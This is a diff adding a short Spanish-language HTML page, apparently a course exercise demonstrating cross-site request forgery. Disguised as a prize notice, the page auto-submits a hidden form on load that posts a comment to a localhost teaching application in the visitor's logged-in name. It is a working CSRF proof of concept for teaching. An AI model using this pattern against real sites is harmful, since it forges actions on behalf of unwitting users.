@@ -1,0 +1,10 @@
+<!doctype html>
+<!-- UT6 · E4 · Página «de un atacante». Ábrela con doble clic (fuera del servidor) mientras tienes la sesión iniciada. -->
+<html lang="es"><head><meta charset="utf-8"><title>¡Has ganado un premio!</title></head>
+<body onload="document.forms[0].submit()">
+  <h1>¡Enhorabuena! Has ganado un premio…</h1>
+  <p>(Esta página envía, sin que lo veas, un comentario a la aplicación en tu nombre.)</p>
+  <form method="post" action="http://localhost/ut6/inicial/comentarios.php" style="display:none">
+    <input name="texto" value="Este comentario lo ha publicado una web ajena (CSRF)">
+  </form>
+</body></html>
